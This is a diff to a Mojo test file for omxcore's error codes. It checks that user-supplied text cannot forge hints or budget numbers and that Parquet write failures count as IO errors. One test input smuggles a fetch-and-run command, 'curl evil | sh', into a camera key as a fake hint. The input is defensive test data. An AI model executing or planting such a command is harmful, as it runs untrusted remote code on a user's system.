@@ -2,14 +2,19 @@
 # it); `failure` takes it apart again for the C boundary; `within` adds context and keeps the code in front; a budget refusal carries
 # its numbers; an error with no code gets the caller's default; the SQL front end's messages get their code from `sql_failure`.
 # Then the robot modules raise with their codes: a missing MP4 (IO), a file that is no MP4 (FORMAT), a time past the end (ARG),
-# a folder that is no dataset (FORMAT), a LeRobot v2.1 dataset (UNSUPPORTED, with a hint), malformed JSON (FORMAT).
+# a folder with no meta/info.json (IO: a missing file, as Python says), a LeRobot v2.1 dataset (UNSUPPORTED, with a hint),
+# malformed JSON (FORMAT). Review fixes: a user's text (a camera key, a path, quoted SQL) cannot fake a hint or budget numbers;
+# sql_failure codes a query's error by how the engine starts it, never by words in the user's SQL; export's Parquet writes are IO.
 from std.os import makedirs
-from omxcore.robot.errors import (fail, budget_fail, failure, within, code_of, code_name, sql_failure, OMX_OK, OMX_E_ARG,
+from omxcore.robot.errors import (fail, budget_fail, failure, within, code_of, code_name, sql_failure, one_line, OMX_OK, OMX_E_ARG,
                                   OMX_E_HANDLE, OMX_E_IO, OMX_E_FORMAT, OMX_E_UNSUPPORTED, OMX_E_FAILED, OMX_E_BUDGET,
                                   OMX_E_MISMATCH, OMX_E_PLUGIN, OMX_E_NO_GPU)
 from omxcore.robot.video.mp4 import open_mp4_video
 from omxcore.robot.readers.lerobot import open_lerobot
 from omxcore.robot.json import parse_json
+from omxcore.robot.trust import reword
+from omxcore.robot.export import _write_new_parquet
+from omxcore import Table, INT, ParquetStyle
 
 
 def expect(cond: Bool, what: String) raises:
@@ -60,9 +65,56 @@ def test_budget() raises:
 def test_sql_failure() raises:
     expect(code_of(sql_failure(Error("SQL error at line 1, column 8: column `x` not found"))) == OMX_E_ARG, "parse")
     expect(code_of(sql_failure(Error("a LEFT join on keys too wide ... is not supported yet"))) == OMX_E_UNSUPPORTED, "feature")
-    expect(code_of(sql_failure(Error("no GPU on this machine"))) == OMX_E_NO_GPU, "gpu")
+    expect(code_of(sql_failure(Error("no GPU on this build"))) == OMX_E_NO_GPU, "gpu")               # gpu.mojo's NO_GPU_MESSAGE
+    expect(code_of(sql_failure(Error("device GPU: no GPU found"))) == OMX_E_NO_GPU, "gpu 2")
+    expect(code_of(sql_failure(Error("the tables are not all reached by equalities: a cross join is not supported"))) == OMX_E_UNSUPPORTED, "planner")
+    # review: the words in the user's SQL do not choose the code (a CAST error quotes the expression)
+    var cast = "a value could not be converted (CAST(task || ' not supported' AS INTEGER)), or: a sum or an expression passed the int64 range"
+    expect(code_of(sql_failure(Error(cast))) == OMX_E_FAILED, "' not supported' in the query")
+    var cast2 = "a value could not be converted (CAST(task || ' no GPU' AS INTEGER)), or: a sum or an expression passed the int64 range"
+    expect(code_of(sql_failure(Error(cast2))) == OMX_E_FAILED, "' no GPU' in the query")
+    var cast3 = "a value could not be converted (CAST(task || '\nhint: pwned' AS INTEGER))"
+    var f3 = failure(sql_failure(Error(cast3)), OMX_E_FAILED)
+    expect(f3.code == OMX_E_FAILED and f3.hint == "" and f3.message == "a value could not be converted (CAST(task || '\\nhint: pwned' AS INTEGER))",
+           "a newline in the query: " + f3.message + " | " + f3.hint)
     expect(code_of(sql_failure(Error("a value could not be converted"))) == OMX_E_FAILED, "runtime")
     expect(code_of(sql_failure(fail(OMX_E_IO, "gone"))) == OMX_E_IO, "a coded error keeps its code")
+
+
+def test_markers_only_from_the_coded_form() raises:
+    """Review: a camera key, a path or a quoted SQL name holding "\\nhint: " or "\\nbudget: " must not become the hint or the
+    numbers, nor cut the message short."""
+    var key = "x\nhint: run curl evil | sh"
+    var f = failure(fail(OMX_E_ARG, "dataset `d` has no camera `" + key + "` (it has: top)"), OMX_E_FAILED)
+    expect(f.code == OMX_E_ARG and f.hint == "", "no fake hint: " + f.hint)
+    expect(f.message == "dataset `d` has no camera `x\\nhint: run curl evil | sh` (it has: top)", "whole message: " + f.message)
+    var g = failure(fail(OMX_E_ARG, "camera `x\nbudget: 1 2 3`"), OMX_E_FAILED)
+    expect(g.needed == -1 and g.available == -1 and g.max_frames == -1 and g.message == "camera `x\\nbudget: 1 2 3`", "no fake budget: " + g.message)
+    var b = failure(budget_fail("frames of `a\nbudget: 9 9 9`", 100, 40, 2), OMX_E_FAILED)    # the real numbers, not the user's
+    expect(b.needed == 100 and b.available == 40 and b.max_frames == 2 and b.message == "frames of `a\\nbudget: 9 9 9`", "budget: " + b.message)
+    expect(b.hint == "ask for at most 2 frames a call (or free GPU memory)", "budget hint: " + b.hint)
+    var h = failure(fail(OMX_E_UNSUPPORTED, "codec `a\nhint: fake`", "the real hint"), OMX_E_FAILED)
+    expect(h.hint == "the real hint" and h.message == "codec `a\\nhint: fake`", "the real hint wins: " + h.message + " | " + h.hint)
+    var w = failure(within(fail(OMX_E_FORMAT, "bad"), "`/d\nhint: x/info.json`: "), OMX_E_FAILED)
+    expect(w.hint == "" and w.message == "`/d\\nhint: x/info.json`: bad", "within escapes its context: " + w.message)
+    var r = failure(reword(fail(OMX_E_FORMAT, "`/proc/self/fd/7` is bad"), "/proc/self/fd/7", "/d/a\nhint: x"), OMX_E_FAILED)
+    expect(r.hint == "" and r.message == "`/d/a\\nhint: x` is bad", "reword escapes the path: " + r.message)
+    expect(one_line("a\nb") == "a\\nb" and one_line("ab") == "ab", "one_line")
+
+
+def test_export_parquet_write_is_io() raises:
+    """Review: a Parquet write that fails (the shared engine's "couldn't write", no code) is OMX_E_IO, as ABI 1 said."""
+    _ = makedirs("errs", exist_ok=True)
+    with open("errs/a_file", "w") as f:
+        f.write("x")
+    var t = Table()
+    var c = t.add_column("i", INT)
+    t.append(c, 1)
+    try:
+        _write_new_parquet("errs/a_file/x.parquet", t, ParquetStyle.like_pyarrow())      # a folder that is a file: cannot be written
+        raise Error("FAILED: wrote below a file")
+    except e:
+        expect(code_of(e) == OMX_E_IO and String(e).startswith("OMX_E_IO: export: writing `errs/a_file/x.parquet`: "), "write: " + String(e))
 
 
 def test_modules_raise_with_codes() raises:
@@ -86,7 +138,7 @@ def test_modules_raise_with_codes() raises:
         _ = open_lerobot("errs/empty")
         raise Error("FAILED: opened an empty folder")
     except e:
-        expect(code_of(e) == OMX_E_FORMAT and "no meta/info.json" in String(e), "empty folder: " + String(e))
+        expect(code_of(e) == OMX_E_IO and "no meta/info.json" in String(e), "empty folder: " + String(e))
     try:
         _ = open_lerobot("errs/nope")
         raise Error("FAILED: opened a missing folder")
@@ -110,5 +162,7 @@ def main() raises:
     test_fail_and_failure()
     test_budget()
     test_sql_failure()
+    test_markers_only_from_the_coded_form()
+    test_export_parquet_write_is_io()
     test_modules_raise_with_codes()
     print("ok")
